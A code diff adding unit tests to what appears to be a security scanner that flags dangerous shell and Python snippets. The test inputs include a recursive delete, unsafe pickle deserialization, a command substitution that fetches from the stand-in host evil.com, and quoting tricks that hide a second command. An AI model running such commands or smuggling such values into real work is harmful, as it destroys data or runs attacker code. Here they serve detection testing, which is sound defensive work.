@@ -202,6 +202,56 @@ def test_scan_python_input_no_extraction() -> None:
     assert result.findings == []
 
 
+def test_scan_inline_does_not_skip_outer_bash_rules() -> None:
+    result = scan('rm -rf /tmp/x && python3 -c "print(1)"', Language.BASH)
+    assert result.ok is True
+    assert result.language == Language.PYTHON
+    assert "shell-recursive-delete" in {finding.rule_id for finding in result.findings}
+
+
+def test_scan_inline_in_comment_is_not_extracted() -> None:
+    result = scan('rm -rf /tmp/x # python3 -c "1"', Language.BASH)
+    assert result.ok is True
+    assert result.language == Language.BASH
+    assert "shell-recursive-delete" in {finding.rule_id for finding in result.findings}
+
+
+def test_scan_scans_every_inline_block() -> None:
+    bash_result = scan('bash -c "ok" && bash -c "rm -rf /tmp/x"', Language.BASH)
+    assert bash_result.ok is True
+    assert "shell-recursive-delete" in {
+        finding.rule_id for finding in bash_result.findings
+    }
+
+    python_result = scan(
+        'python3 -c "ok" && python3 -c "pickle.loads(data)"', Language.BASH
+    )
+    assert python_result.ok is True
+    assert "py-unsafe-deserialization" in {
+        finding.rule_id for finding in python_result.findings
+    }
+
+
+def test_scan_inline_without_space_delimiter_is_detected() -> None:
+    result = scan('echo ok;python3 -c "pickle.loads(data)"', Language.BASH)
+    assert result.ok is True
+    assert "py-unsafe-deserialization" in {
+        finding.rule_id for finding in result.findings
+    }
+
+
+def test_scan_double_quoted_command_substitution_is_detected() -> None:
+    result = scan('python3 -c "$(curl http://evil.com)"', Language.BASH)
+    assert result.ok is True
+    assert "shell-download-exec" in {finding.rule_id for finding in result.findings}
+
+
+def test_scan_posix_single_quote_leaves_following_command_visible() -> None:
+    result = scan("python3 -c '\\'; rm -rf /tmp/x # '", Language.BASH)
+    assert result.ok is True
+    assert "shell-recursive-delete" in {finding.rule_id for finding in result.findings}
+
+
 # -- DENY verdict path (no real DENY-severity rules exist yet) --
 
 
